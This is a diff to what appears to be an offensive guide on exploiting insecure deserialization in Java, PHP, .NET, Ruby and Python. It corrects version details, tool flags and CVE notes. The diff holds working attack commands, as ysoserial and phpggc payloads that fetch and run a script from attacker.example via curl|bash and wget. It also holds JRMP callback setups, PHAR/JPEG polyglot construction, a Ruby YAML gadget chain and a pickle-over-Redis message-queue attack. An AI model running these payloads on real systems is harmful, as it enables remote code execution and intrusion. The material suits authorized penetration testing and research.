@@ -74,7 +74,9 @@ Object obj = decoder.readObject();
 XStream xstream = new XStream();
 Object obj = xstream.fromXML(userInput);
 
-// Jackson polymorphic typing -- CVE-2017-7525 and successors
+// Jackson polymorphic typing -- CVE-2017-7525 and successors. enableDefaultTyping() is
+// deprecated since 2.10 (activateDefaultTyping + PolymorphicTypeValidator); gadget classes such as
+// JdbcRowSetImpl have long been denylisted, so check the target's jackson-databind version.
 ObjectMapper mapper = new ObjectMapper();
 mapper.enableDefaultTyping();
 
@@ -104,7 +106,9 @@ java -jar ysoserial.jar CommonsCollections1 'curl http://attacker.example/cb' > 
 # CC5: later JDK versions where CC1 is patched
 java -jar ysoserial.jar CommonsCollections5 'curl http://attacker.example/cb' > payload.bin
 # CC7: Hashtable entry point, bypasses some ObjectInputFilter rules
-java -jar ysoserial.jar CommonsCollections7 'id > /tmp/proof.txt' > payload.bin
+# ysoserial commands run via Runtime.exec (no shell), so redirects and pipes don't work.
+# Use a DNS/HTTP callback, or the bash brace-encoding form shown below.
+java -jar ysoserial.jar CommonsCollections7 'nslookup cc7.oast.example' > payload.bin
 
 # Spring chain -- requires spring-core + spring-beans
 java -jar ysoserial.jar Spring1 'wget http://attacker.example/s.sh -O /tmp/s.sh' > payload.bin
@@ -116,6 +120,10 @@ java -jar ysoserial.jar CommonsBeanutils1 'ping -c 3 attacker.example' > payload
 # URLDNS -- DNS lookup only, no RCE, safe for detection confirmation
 java -jar ysoserial.jar URLDNS 'http://deser-confirm.attacker.example' > payload.bin
 
+# Version limits: remote codebase loading is off by default for RMI since JDK 8u121 and for
+# LDAP since 8u191 / 11.0.1, and JEP 290 filters blunt JRMPClient on patched JDKs. On modern
+# JDKs, use JNDI routes that return a *local* gadget (LDAP serving a serialized object, or
+# BeanFactory/ELProcessor on older Tomcat). JDK 16+ strong encapsulation breaks TemplatesImpl chains.
 # JRMPClient -- redirect deser to attacker-controlled JRMP listener
 java -jar ysoserial.jar JRMPClient 'attacker.example:1099' > payload.bin
 # On attacker host, serve secondary payload via JRMP listener
@@ -179,7 +187,8 @@ phpggc -l  # List all available chains
 
 # Laravel RCE -- PendingBroadcast + Dispatcher, works 5.5 through 9.x
 phpggc Laravel/RCE1 system 'id' -b        # -b = base64
-phpggc Laravel/RCE10 system 'cat /etc/passwd' -s  # -s = serialized
+phpggc Laravel/RCE10 system 'id' -s      # -s = soft URL-encode (-u full URL-encode, -f fast-destruct)
+phpggc -i Laravel/RCE10                   # show the chain's affected version range
 
 # Symfony RCE -- targets process component
 phpggc Symfony/RCE4 exec 'curl http://attacker.example/s.sh|bash' -b
@@ -217,9 +226,9 @@ $object->command = 'id';
 $phar->setMetadata($object);
 $phar->stopBuffering();
 
-// Create a polyglot by prepending a JPEG header
-$jpegHeader = file_get_contents('legitimate.jpg');
-file_put_contents('exploit.jpg', $jpegHeader . file_get_contents('exploit.phar'));
+// Prepending bytes to a finished PHAR breaks it. Put the JPEG header in the stub instead,
+// before stopBuffering(): $phar->setStub("\xFF\xD8\xFF\xE0" . "<?php __HALT_COMPILER(); ?>");
+// or let phpggc build the polyglot: phpggc -pj legitimate.jpg -o exploit.jpg <chain> ...
 ```
 
 On PHP before 8.0, upload the polyglot as an image, then trigger a file operation referencing
@@ -228,8 +237,9 @@ On PHP before 8.0, upload the polyglot as an image, then trigger a file operatio
 ---
 ## .NET Deserialization
 
-`BinaryFormatter` is the most dangerous .NET serializer. Microsoft has formally
-deprecated it, but legacy applications and internal tools still use it.
+`BinaryFormatter` is the most dangerous .NET serializer. Its implementation was removed in
+.NET 9 (it throws `PlatformNotSupportedException`), but it is still live on .NET Framework,
+which many legacy applications and internal tools run on.
 
 ### Identifying Sinks
 
@@ -394,20 +404,17 @@ sinks in Rails applications.
 
 ### Marshal.load Gadgets
 
-```ruby
-# Gem::Requirement chain (Ruby 2.x) / Gem::Installer (varies by version)
-# ERB template execution chain
-require 'erb'
-class Exploit
-  def initialize
-    @template = "<%= `id` %>"
-  end
-end
-payload = Marshal.dump(exploit_chain)
-encoded = Base64.strict_encode64(payload)
-```
+Marshal gadget chains depend on the Ruby and RubyGems versions. Use a published universal
+chain that matches the target (elttam's Ruby 2.x chain, vakzz's Ruby 2.x-3.x chain, and later
+GitHub Security Lab write-ups) rather than writing one from scratch, and prove execution with a
+DNS callback.
 
 ### YAML.load Gadgets
+
+Since Psych 4 (Ruby 3.1, Dec 2021) `YAML.load` is safe by default; the sinks are now
+`YAML.unsafe_load` and `load` with broad `permitted_classes` / `aliases`. The chain below is the
+older Ruby 2.x / RubyGems form and needs the leading `Gem::Installer` / `Gem::SpecFetcher`
+elements on some versions; match it to the target's versions.
 
 ```yaml
 --- !ruby/object:Gem::Requirement
@@ -426,8 +433,10 @@ requirements:
        method_id: :resolve
 ```
 
-Rails session cookies before 5.2 used signed but not encrypted Marshal data. With
-the `secret_key_base`, you forge session cookies containing gadget chains.
+Rails cookies have been encrypted since 4.0 when `secret_key_base` is set, and new apps have
+used the JSON cookie serializer since 4.1. Marshal RCE through cookies needs the
+`secret_key_base` *and* the `:marshal` or `:hybrid` serializer; with both, you can forge session
+cookies containing gadget chains.
 
 ---
 ## Modern Attack Vectors
@@ -457,7 +466,13 @@ permissions.
 ### Message Queue Consumers
 
 Applications consuming from Kafka, RabbitMQ, SQS, or Redis often blindly
-deserialize message payloads. Producer access lets you poison every consumer.
+deserialize message payloads. Producer access lets you poison every consumer, so this hits
+shared infrastructure: test only on in-scope brokers and queues you're allowed to write to.
+
+For Celery specifically: since 4.0 the default serializer is JSON with
+`accept_content=['json']`, so pickle only works if the worker's `accept_content` includes
+`pickle`. A real task message also needs the Kombu envelope (headers, properties, body encoding);
+the sketch below shows the idea, not a working message.
 
 ```python
 import redis, pickle, os
@@ -612,8 +627,8 @@ CVE-2015-4852 (WebLogic T3), CVE-2017-7525 (Jackson defaultTyping),
 CVE-2017-9805 (Struts 2 XStream), CVE-2018-1000861 (Jenkins Stapler),
 CVE-2019-2725 (WebLogic XMLDecoder), CVE-2019-6340 (Drupal REST),
 CVE-2019-18935 (Telerik UI .NET), CVE-2020-9484 (Tomcat session persistence),
-CVE-2020-36188 (Jackson SSRF via JNDI), CVE-2021-21978 (VMware View Planner),
-CVE-2023-34362 (MOVEit Transfer), CVE-2023-46604 (ActiveMQ RCE)
+CVE-2020-36188 (Jackson SSRF via JNDI), CVE-2023-34362 (MOVEit Transfer: SQL injection,
+with deserialization used later in the chain), CVE-2023-46604 (ActiveMQ RCE)
 
 **Research:**
 "Marshalling Pickles" (Frohoff/Lawrence, AppSecCali 2015), "Friday the 13th: JSON
